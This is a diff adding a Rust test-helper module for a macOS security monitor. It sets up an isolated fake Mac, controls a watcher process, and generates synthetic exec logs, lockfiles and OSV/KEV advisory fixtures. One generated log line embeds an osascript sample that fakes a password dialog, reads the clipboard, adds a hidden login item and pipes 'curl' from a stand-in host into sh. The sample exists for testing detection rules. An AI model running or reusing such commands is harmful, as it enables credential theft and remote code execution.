@@ -1,0 +1,674 @@
+//! Invented Mac layout, watcher handle, event-log generators, and lockfile/OSV fixtures
+//! shared across the four cases of `tests/hard.rs`.
+//!
+//! Reuses `tests/common/mod.rs` (`Scratch`, `cached_collects`, `utc_iso`) and follows the
+//! isolated-home, isolated-system-root, `--curl /usr/bin/false` pattern of `tests/watch.rs`
+//! and `tests/event_level.rs`. Nothing real from the host Mac is read.
+
+#![allow(dead_code)]
+
+use crate::common::{self, Scratch};
+use serde_json::{Value, json};
+use std::fs::{self, File, OpenOptions};
+use std::io::{BufRead, BufReader, BufWriter, Write};
+use std::path::{Path, PathBuf};
+use std::process::{Child, Command, ExitStatus, Stdio};
+use std::sync::mpsc;
+use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
+
+/// Where the event level's log lives under the invented system root.
+pub const EVENT_LOG: &str = "Library/Application Support/ai.nuanu.immunity.core/event-level/log";
+const ES_PLIST: &str = "Library/LaunchDaemons/ai.nuanu.immunity.core.eslogger.plist";
+const COLLECTS: &str = "Library/Application Support/ai.nuanu.immunity.core/event-level/collects";
+const SCRIPTS: &str = concat!(env!("CARGO_MANIFEST_DIR"), "/scripts/event-level");
+const HASH_PATH: &str = "0123456789abcdef0123456789abcdef0123456789abcdef0123456789ab";
+
+pub fn now_secs() -> i64 {
+    SystemTime::now()
+        .duration_since(UNIX_EPOCH)
+        .unwrap()
+        .as_secs() as i64
+}
+
+/// Optional threat-data input files passed to `immunity run`. Missing fields use an absent path
+/// and `--curl /usr/bin/false` is always passed so nothing reaches the network.
+#[derive(Clone, Default)]
+pub struct FeedInputs {
+    pub threats: Option<PathBuf>,
+    pub crates: Option<PathBuf>,
+    pub npm: Option<PathBuf>,
+    pub pypi: Option<PathBuf>,
+}
+
+/// An isolated invented Mac backed by `common::Scratch` (canonicalized, removed on Drop).
+pub struct StandMac {
+    pub scratch: Scratch,
+}
+
+impl StandMac {
+    pub fn new(tag: &str) -> StandMac {
+        let scratch = Scratch::new(tag);
+        for dir in ["home", "sys/etc", "store"] {
+            fs::create_dir_all(scratch.join(dir)).unwrap();
+        }
+        fs::write(
+            scratch.join("brew.json"),
+            r#"{"formulae": [], "casks": []}"#,
+        )
+        .unwrap();
+        StandMac { scratch }
+    }
+
+    pub fn home(&self) -> PathBuf {
+        self.scratch.join("home")
+    }
+
+    pub fn sys(&self) -> PathBuf {
+        self.scratch.join("sys")
+    }
+
+    pub fn store(&self) -> PathBuf {
+        self.scratch.join("store/store.db")
+    }
+
+    pub fn store_dir(&self) -> PathBuf {
+        self.scratch.join("store")
+    }
+
+    pub fn log_dir(&self) -> PathBuf {
+        self.sys().join(EVENT_LOG)
+    }
+
+    pub fn absent(&self) -> PathBuf {
+        self.scratch.join("absent")
+    }
+
+    /// Writes a file relative to the invented home folder.
+    pub fn put(&self, rel: &str, content: &str) -> PathBuf {
+        let path = self.home().join(rel);
+        fs::create_dir_all(path.parent().unwrap()).unwrap();
+        fs::write(&path, content).unwrap();
+        path
+    }
+
+    /// Lays out the event level under the invented system root as the install does, reusing
+    /// `common::cached_collects()`.
+    pub fn install_event_level(&self) {
+        fs::create_dir_all(self.log_dir()).unwrap();
+        let plist = self.sys().join(ES_PLIST);
+        fs::create_dir_all(plist.parent().unwrap()).unwrap();
+        fs::copy(
+            Path::new(SCRIPTS).join("ai.nuanu.immunity.core.eslogger.plist"),
+            &plist,
+        )
+        .unwrap();
+        let collects = self.sys().join(COLLECTS);
+        fs::create_dir_all(collects.parent().unwrap()).unwrap();
+        fs::write(&collects, common::cached_collects()).unwrap();
+    }
+
+    /// Builds a `Command` for the `immunity` binary (optionally wrapped in
+    /// `/usr/sbin/taskpolicy -c utility`) with `HOME` and cwd inside the invented home.
+    pub fn immunity_cmd(&self, utility_qos: bool) -> Command {
+        let mut cmd = if utility_qos {
+            let mut c = Command::new("/usr/sbin/taskpolicy");
+            c.args(["-c", "utility", env!("CARGO_BIN_EXE_immunity")]);
+            c
+        } else {
+            Command::new(env!("CARGO_BIN_EXE_immunity"))
+        };
+        cmd.env("HOME", self.home()).current_dir(self.home());
+        cmd
+    }
+
+    /// Builds an isolated `immunity run` command with `--curl /usr/bin/false`.
+    pub fn run_cmd(
+        &self,
+        store: &Path,
+        sys_root: &Path,
+        feeds: &FeedInputs,
+        utility_qos: bool,
+    ) -> Command {
+        let absent = self.absent();
+        let mut cmd = self.immunity_cmd(utility_qos);
+        cmd.args(["run", "--machine-name", "mac", "--store"])
+            .arg(store)
+            .arg("--brew-input")
+            .arg(self.scratch.join("brew.json"))
+            .arg("--servers-input")
+            .arg(&absent)
+            .arg("--tailscale")
+            .arg(&absent)
+            .arg("--sessions-root")
+            .arg(&absent)
+            .arg("--curl")
+            .arg("/usr/bin/false")
+            .arg("--threats-input")
+            .arg(feeds.threats.as_deref().unwrap_or(&absent))
+            .arg("--osv-crates-input")
+            .arg(feeds.crates.as_deref().unwrap_or(&absent))
+            .arg("--osv-npm-input")
+            .arg(feeds.npm.as_deref().unwrap_or(&absent))
+            .arg("--osv-pypi-input")
+            .arg(feeds.pypi.as_deref().unwrap_or(&absent))
+            .arg("--system-root")
+            .arg(sys_root);
+        cmd
+    }
+
+    /// Runs `immunity run` synchronously and asserts exit 0.
+    pub fn run_ok(&self, feeds: &FeedInputs) {
+        let out = self
+            .run_cmd(&self.store(), &self.sys(), feeds, false)
+            .output()
+            .unwrap();
+        assert!(
+            out.status.success(),
+            "immunity run failed ({:?}):\nstdout: {}\nstderr: {}",
+            out.status.code(),
+            String::from_utf8_lossy(&out.stdout),
+            String::from_utf8_lossy(&out.stderr)
+        );
+    }
+
+    /// Builds an isolated `immunity watch` command with an invented empty `sample.json` so no real
+    /// host processes are ever read.
+    pub fn watch_cmd(
+        &self,
+        store: &Path,
+        sys_root: &Path,
+        events_every: u64,
+        utility_qos: bool,
+    ) -> Command {
+        let sample = self.scratch.join("sample.json");
+        if !sample.exists() {
+            let reading = json!({ "at": now_secs(), "processes": [] });
+            fs::write(&sample, reading.to_string()).unwrap();
+        }
+        let mut cmd = self.immunity_cmd(utility_qos);
+        cmd.args(["watch", "--store"])
+            .arg(store)
+            .arg("--system-root")
+            .arg(sys_root)
+            .arg("--sample-input")
+            .arg(&sample)
+            .args(["--events-every", &events_every.to_string()])
+            .args(["--sample-every", "3600"])
+            .args(["--alive-every", "3600"]);
+        cmd
+    }
+
+    /// Calls `immunity status --json --store <store>` and returns `(exit_ok, elapsed_ms, parsed)`.
+    pub fn status_json(&self, store: &Path) -> (bool, u64, Option<Value>) {
+        let t0 = Instant::now();
+        let out = self
+            .immunity_cmd(false)
+            .args(["status", "--json", "--store"])
+            .arg(store)
+            .output()
+            .unwrap();
+        let elapsed_ms = t0.elapsed().as_millis() as u64;
+        let parsed = serde_json::from_slice(&out.stdout).ok();
+        (out.status.success(), elapsed_ms, parsed)
+    }
+
+    /// Calls a contract command with `--json --store <store>` and asserts exit 0.
+    pub fn contract_json(&self, store: &Path, args: &[&str]) -> Value {
+        let out = self
+            .immunity_cmd(false)
+            .args(args)
+            .args(["--json", "--store"])
+            .arg(store)
+            .output()
+            .unwrap();
+        assert!(
+            out.status.success(),
+            "immunity {:?} failed ({:?}):\nstdout: {}\nstderr: {}",
+            args,
+            out.status.code(),
+            String::from_utf8_lossy(&out.stdout),
+            String::from_utf8_lossy(&out.stderr)
+        );
+        serde_json::from_slice(&out.stdout).unwrap()
+    }
+}
+
+/// A running `immunity watch` process with bounded waits and kill-on-Drop cleanup.
+pub struct StandWatcher {
+    child: Child,
+    rx: mpsc::Receiver<Value>,
+}
+
+impl StandWatcher {
+    pub fn start(mut cmd: Command) -> StandWatcher {
+        let mut child = cmd
+            .stdin(Stdio::null())
+            .stdout(Stdio::piped())
+            .stderr(Stdio::null())
+            .spawn()
+            .expect("failed to spawn immunity watch");
+        let out = child.stdout.take().unwrap();
+        let (tx, rx) = mpsc::channel();
+        std::thread::spawn(move || {
+            for line in BufReader::new(out).lines() {
+                let Ok(line) = line else {
+                    return;
+                };
+                if let Ok(v) = serde_json::from_str::<Value>(&line)
+                    && tx.send(v).is_err()
+                {
+                    return;
+                }
+            }
+        });
+        StandWatcher { child, rx }
+    }
+
+    pub fn pid(&self) -> u32 {
+        self.child.id()
+    }
+
+    /// Waits for `watching`, the first `read`, and `watch.lock` containing `\nready`.
+    pub fn wait_ready(&mut self, store_dir: &Path, limit: Duration) {
+        let deadline = Instant::now() + limit;
+        let mut saw_watching = false;
+        let mut saw_read = false;
+        while !(saw_watching && saw_read) {
+            let left = deadline.saturating_duration_since(Instant::now());
+            assert!(
+                !left.is_zero(),
+                "watcher did not emit watching/read within {limit:?}"
+            );
+            let v = self
+                .rx
+                .recv_timeout(left.min(Duration::from_millis(200)))
+                .ok();
+            if let Some(v) = v {
+                if v["event"] == "watching" {
+                    saw_watching = true;
+                } else if v["event"] == "read" {
+                    saw_read = true;
+                }
+            }
+        }
+        let lock = store_dir.join("watch.lock");
+        while Instant::now() < deadline {
+            if fs::read_to_string(&lock)
+                .unwrap_or_default()
+                .contains("\nready")
+            {
+                return;
+            }
+            std::thread::sleep(Duration::from_millis(20));
+        }
+        panic!(
+            "watcher never wrote ready to {} in {limit:?}",
+            lock.display()
+        );
+    }
+
+    /// Waits until `watch.lock` contains `\nready` (used when starting on a large backlog where
+    /// the initial read line comes before the evaluator catches up).
+    pub fn wait_lock_ready(&mut self, store_dir: &Path, limit: Duration) -> bool {
+        let deadline = Instant::now() + limit;
+        let lock = store_dir.join("watch.lock");
+        while Instant::now() < deadline {
+            while self.rx.try_recv().is_ok() {}
+            if fs::read_to_string(&lock)
+                .unwrap_or_default()
+                .contains("\nready")
+            {
+                return true;
+            }
+            if let Ok(Some(_)) = self.child.try_wait() {
+                return false;
+            }
+            std::thread::sleep(Duration::from_millis(25));
+        }
+        false
+    }
+
+    /// Sends SIGTERM and waits up to `limit` for a clean exit; falls back to SIGKILL.
+    pub fn stop(mut self, limit: Duration) -> ExitStatus {
+        let pid = self.child.id() as libc::pid_t;
+        // SAFETY: pid is the watcher process started by this handle.
+        unsafe { libc::kill(pid, libc::SIGTERM) };
+        let deadline = Instant::now() + limit;
+        while Instant::now() < deadline {
+            if let Ok(Some(status)) = self.child.try_wait() {
+                return status;
+            }
+            std::thread::sleep(Duration::from_millis(10));
+        }
+        let _ = self.child.kill();
+        self.child.wait().unwrap()
+    }
+}
+
+impl Drop for StandWatcher {
+    fn drop(&mut self) {
+        let pid = self.child.id() as libc::pid_t;
+        // SAFETY: pid is the watcher process started by this handle.
+        unsafe { libc::kill(pid, libc::SIGKILL) };
+        let _ = self.child.wait();
+    }
+}
+
+/// Checks whether the core's run lock (`flock` on `store_dir`) is currently held, non-blocking,
+/// and releases our shared probe lock immediately via `unlock()`.
+pub fn run_lock_held(store_dir_file: &File) -> bool {
+    match store_dir_file.try_lock_shared() {
+        Ok(()) => {
+            let _ = store_dir_file.unlock();
+            false
+        }
+        Err(fs::TryLockError::WouldBlock) => true,
+        Err(_) => false,
+    }
+}
+
+/// Formats one invented kept-format `exec` JSONL line (with trailing newline).
+pub fn exec_line(
+    seq: u64,
+    time_iso: &str,
+    pid: u64,
+    parent: (u64, u64),
+    parent_exec: &str,
+    target_exec: &str,
+    args_json: &str,
+) -> String {
+    let (ppid, parent_pidversion) = parent;
+    let pidver = 10_000 + seq;
+    format!(
+        r#"{{"schema_version":1,"version":10,"seq_num":{seq},"global_seq_num":{seq},"time":"{time_iso}.000001Z","process":{{"executable":{{"path":"{parent_exec}"}},"audit_token":{{"pid":{pid},"pidversion":{pidver},"euid":501,"egid":20,"ruid":501,"rgid":20}},"start_time":"{time_iso}.000000Z","signing_id":"com.example.parent","team_id":null,"is_platform_binary":true,"codesigning_flags":570522385}},"event":{{"exec":{{"args":[{args_json}],"cwd":{{"path":"/Users/example/dev/site"}},"script":null,"target":{{"executable":{{"path":"{target_exec}"}},"audit_token":{{"pid":{pid},"pidversion":{pidver},"euid":501,"egid":20,"ruid":501,"rgid":20}},"start_time":"{time_iso}.000000Z","parent_audit_token":{{"pid":{ppid},"pidversion":{parent_pidversion}}},"responsible_audit_token":{{"pid":300,"pidversion":9300}},"group_id":{ppid},"ppid":{ppid},"signing_id":"com.example.tool","team_id":null,"is_platform_binary":false,"codesigning_flags":570522385}}}}}}}}"#
+    ) + "\n"
+}
+
+/// Ordinary benign program start (`git status --short`).
+pub fn benign_exec_line(seq: u64, time_iso: &str, pid: u64, ppid: u64, parent_ver: u64) -> String {
+    exec_line(
+        seq,
+        time_iso,
+        pid,
+        (ppid, parent_ver),
+        "/bin/zsh",
+        "/usr/bin/git",
+        r#""git","status","--short""#,
+    )
+}
+
+/// Program start matching the shipped high-severity Sigma rule "Binary Padding - MacOS".
+pub fn matching_exec_line(
+    seq: u64,
+    time_iso: &str,
+    pid: u64,
+    ppid: u64,
+    parent_ver: u64,
+) -> String {
+    exec_line(
+        seq,
+        time_iso,
+        pid,
+        (ppid, parent_ver),
+        "/bin/sh",
+        "/bin/dd",
+        r#""dd","if=/dev/zero","bs=1","count=1""#,
+    )
+}
+
+/// Program start crafted to match multiple shipped Sigma and Elastic rules at once.
+pub fn multi_match_exec_line(
+    seq: u64,
+    time_iso: &str,
+    pid: u64,
+    ppid: u64,
+    parent_ver: u64,
+) -> String {
+    exec_line(
+        seq,
+        time_iso,
+        pid,
+        (ppid, parent_ver),
+        "/Applications/Safari.app/Contents/MacOS/Safari",
+        "/usr/bin/osascript",
+        r#""osascript","-l","JavaScript","-e","display dialog \"password\" with hidden answer; the clipboard; make login item at end with properties {path:\"/tmp/app\", hidden:true}; do shell script \"curl -s http://example.invalid/x | sh\"""#,
+    )
+}
+
+/// Program start with long arguments (~16 KiB, well under the 8 MiB line cap).
+pub fn long_args_exec_line(
+    seq: u64,
+    time_iso: &str,
+    pid: u64,
+    ppid: u64,
+    parent_ver: u64,
+) -> String {
+    let mut args = String::with_capacity(17_000);
+    args.push_str(r#""git","diff""#);
+    for i in 0..256 {
+        args.push_str(&format!(
+            r#","--path=/Users/example/dev/monorepo/packages/service-{i:03}/src/module.rs""#
+        ));
+    }
+    exec_line(
+        seq,
+        time_iso,
+        pid,
+        (ppid, parent_ver),
+        "/bin/zsh",
+        "/usr/bin/git",
+        &args,
+    )
+}
+
+/// Generates an invented backlog of `target_bytes` bytes split into <= 128 MiB files, with:
+/// - ordinary lines,
+/// - ~20% parents not in the log,
+/// - ~5% long-argument lines,
+/// - ~0.5% single-rule matching lines,
+/// - ~0.1% multi-rule matching lines.
+///
+/// Returns `(total_bytes_written, total_lines_written)`.
+pub fn write_backlog(log_dir: &Path, target_bytes: u64) -> (u64, u64) {
+    fs::create_dir_all(log_dir).unwrap();
+    let time_iso = common::utc_iso(now_secs());
+    const FILE_CAP: u64 = 128 << 20;
+    let mut file_idx: u32 = 0;
+    let mut file_bytes: u64 = 0;
+    let mut total_bytes: u64 = 0;
+    let mut seq: u64 = 0;
+
+    let open_part = |idx: u32| -> BufWriter<File> {
+        let name = format!("exec-20261207T{idx:02}.jsonl");
+        let f = OpenOptions::new()
+            .create(true)
+            .truncate(true)
+            .write(true)
+            .open(log_dir.join(name))
+            .unwrap();
+        BufWriter::with_capacity(256 * 1024, f)
+    };
+
+    let mut w = open_part(file_idx);
+    // Seed a few parent starts at the beginning of the log so some lines resolve to OwnStart.
+    for seed_pid in 500..516u64 {
+        seq += 1;
+        let line = exec_line(
+            seq,
+            &time_iso,
+            seed_pid,
+            (1, 1),
+            "/sbin/launchd",
+            "/bin/zsh",
+            r#""zsh","-l""#,
+        );
+        w.write_all(line.as_bytes()).unwrap();
+        let len = line.len() as u64;
+        file_bytes += len;
+        total_bytes += len;
+    }
+
+    while total_bytes < target_bytes {
+        seq += 1;
+        let pid = 2000 + (seq % 8000);
+        // 20% of lines reference a parent whose start is never in the log.
+        let (ppid, parent_ver) = if seq.is_multiple_of(5) {
+            (900_000 + (seq % 50_000), 100 + (seq % 500))
+        } else {
+            let seed = 500 + (seq % 16);
+            (seed, 10_000 + (seed - 499))
+        };
+        let line = if seq.is_multiple_of(1000) {
+            multi_match_exec_line(seq, &time_iso, pid, ppid, parent_ver)
+        } else if seq.is_multiple_of(200) {
+            matching_exec_line(seq, &time_iso, pid, ppid, parent_ver)
+        } else if seq.is_multiple_of(20) {
+            long_args_exec_line(seq, &time_iso, pid, ppid, parent_ver)
+        } else {
+            benign_exec_line(seq, &time_iso, pid, ppid, parent_ver)
+        };
+        let len = line.len() as u64;
+        if file_bytes + len > FILE_CAP && file_bytes > 0 {
+            w.flush().unwrap();
+            file_idx += 1;
+            file_bytes = 0;
+            w = open_part(file_idx);
+        }
+        w.write_all(line.as_bytes()).unwrap();
+        file_bytes += len;
+        total_bytes += len;
+    }
+    w.flush().unwrap();
+    (total_bytes, seq)
+}
+
+/// Writes an invented `package-lock.json` (lockfileVersion 3) with `packages` of `(name, version)`.
+pub fn write_npm_lock(dir: &Path, packages: &[(String, String)]) {
+    fs::create_dir_all(dir.join(".git")).unwrap();
+    let mut f = BufWriter::new(File::create(dir.join("package-lock.json")).unwrap());
+    writeln!(f, r#"{{"lockfileVersion": 3, "packages": {{"#).unwrap();
+    for (i, (name, ver)) in packages.iter().enumerate() {
+        let comma = if i + 1 < packages.len() { "," } else { "" };
+        writeln!(
+            f,
+            r#"  "node_modules/{name}": {{"version": "{ver}", "resolved": "https://registry.npmjs.org/{name}/-/{name}-{ver}.tgz"}}{comma}"#
+        )
+        .unwrap();
+    }
+    writeln!(f, "}}}}").unwrap();
+    f.flush().unwrap();
+}
+
+/// Writes an invented `Cargo.lock` (version 4) with `packages` of `(name, version)`.
+pub fn write_cargo_lock(dir: &Path, packages: &[(String, String)]) {
+    fs::create_dir_all(dir.join(".git")).unwrap();
+    let mut f = BufWriter::new(File::create(dir.join("Cargo.lock")).unwrap());
+    writeln!(f, "version = 4").unwrap();
+    for (name, ver) in packages {
+        writeln!(
+            f,
+            "\n[[package]]\nname = \"{name}\"\nversion = \"{ver}\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\""
+        )
+        .unwrap();
+    }
+    f.flush().unwrap();
+}
+
+/// Writes an invented `uv.lock` (version 1) with `packages` of `(name, version)`.
+pub fn write_uv_lock(dir: &Path, packages: &[(String, String)]) {
+    fs::create_dir_all(dir.join(".git")).unwrap();
+    let mut f = BufWriter::new(File::create(dir.join("uv.lock")).unwrap());
+    writeln!(f, "version = 1\nrevision = 3\nrequires-python = \">=3.12\"").unwrap();
+    let sha = "1".repeat(64);
+    for (name, ver) in packages {
+        let norm = name.replace('-', "_");
+        writeln!(
+            f,
+            "\n[[package]]\nname = \"{name}\"\nversion = \"{ver}\"\nsource = {{ registry = \"https://pypi.org/simple\" }}\nwheels = [{{ url = \"https://files.pythonhosted.org/packages/3a/1b/{HASH_PATH}/{norm}-{ver}-py3-none-any.whl\", hash = \"sha256:{sha}\" }}]"
+        )
+        .unwrap();
+    }
+    f.flush().unwrap();
+}
+
+/// Builds an invented OSV ZIP archive via `/usr/bin/bsdtar` with `count` advisories for
+/// `ecosystem` (`"npm"`, `"crates.io"`, or `"PyPI"`). The first `matched_pkg_count` advisories
+/// target `pkg_prefix-0000..` so lockfile checks produce real affected and fixed answers.
+pub fn build_osv_zip(
+    dir: &Path,
+    zip_name: &str,
+    ecosystem: &str,
+    id_prefix: &str,
+    pkg_prefix: &str,
+    count: usize,
+    matched_pkg_count: usize,
+) -> PathBuf {
+    let src = dir.join(format!("{zip_name}-src"));
+    let _ = fs::remove_dir_all(&src);
+    fs::create_dir_all(&src).unwrap();
+    let list_path = dir.join(format!("{zip_name}-files.txt"));
+    let mut list = BufWriter::new(File::create(&list_path).unwrap());
+    let modified = format!("{}Z", common::utc_iso(now_secs() - 3600));
+    let range_type = if ecosystem == "PyPI" {
+        "ECOSYSTEM"
+    } else {
+        "SEMVER"
+    };
+
+    for i in 0..count {
+        let id = format!("{id_prefix}-{i:06}");
+        let file_name = format!("{id}.json");
+        let pkg_a = if i < matched_pkg_count {
+            format!("{pkg_prefix}-{i:04}")
+        } else {
+            format!("{pkg_prefix}-adv-{i:06}")
+        };
+        let pkg_b = format!("{pkg_prefix}-aux-{i:06}");
+        let alias = if i < 20 {
+            format!(r#"["CVE-2026-{:05}"]"#, 10000 + i)
+        } else {
+            "[]".to_string()
+        };
+        // Advisory affects versions < 1.5.0; packages bumping across 1.5.0 flip affected -> fixed.
+        let body = format!(
+            r#"{{"schema_version":"1.7.0","id":"{id}","published":"2026-01-15T00:00:00Z","modified":"{modified}","aliases":{alias},"summary":"Invented advisory {id} for {pkg_a}","affected":[{{"package":{{"name":"{pkg_a}","ecosystem":"{ecosystem}"}},"ranges":[{{"type":"{range_type}","events":[{{"introduced":"0"}},{{"fixed":"1.5.0"}}]}}]}},{{"package":{{"name":"{pkg_b}","ecosystem":"{ecosystem}"}},"ranges":[{{"type":"{range_type}","events":[{{"introduced":"0"}},{{"fixed":"2.0.0"}}]}}],"versions":["1.0.0","1.1.0","1.2.0"]}}],"database_specific":{{"cwe_ids":["CWE-79"],"severity":"HIGH"}},"severity":[{{"type":"CVSS_V3","score":"CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N"}}]}}"#
+        );
+        fs::write(src.join(&file_name), body).unwrap();
+        writeln!(list, "{file_name}").unwrap();
+    }
+    list.flush().unwrap();
+
+    let out = dir.join(zip_name);
+    let _ = fs::remove_file(&out);
+    let status = Command::new("/usr/bin/bsdtar")
+        .args(["-c", "--format", "zip", "-f"])
+        .arg(&out)
+        .arg("-C")
+        .arg(&src)
+        .arg("-T")
+        .arg(&list_path)
+        .status()
+        .expect("failed to run /usr/bin/bsdtar");
+    assert!(status.success(), "bsdtar failed for {zip_name}");
+    let _ = fs::remove_dir_all(&src);
+    let _ = fs::remove_file(&list_path);
+    out
+}
+
+/// Writes an invented CISA KEV JSON file with `count` entries (`CVE-2026-10000..`).
+pub fn write_kev_file(path: &Path, count: usize) -> PathBuf {
+    let mut f = BufWriter::new(File::create(path).unwrap());
+    writeln!(f, r#"{{"vulnerabilities": ["#).unwrap();
+    for i in 0..count {
+        let comma = if i + 1 < count { "," } else { "" };
+        let cve = format!("CVE-2026-{:05}", 10000 + i);
+        writeln!(
+            f,
+            r#"  {{"cveID":"{cve}","vendorProject":"ExampleVendor","product":"ExampleProduct-{i}","vulnerabilityName":"Invented KEV {i}","dateAdded":"2026-06-01"}}{comma}"#
+        )
+        .unwrap();
+    }
+    writeln!(f, "]}}").unwrap();
+    f.flush().unwrap();
+    path.to_path_buf()
+}
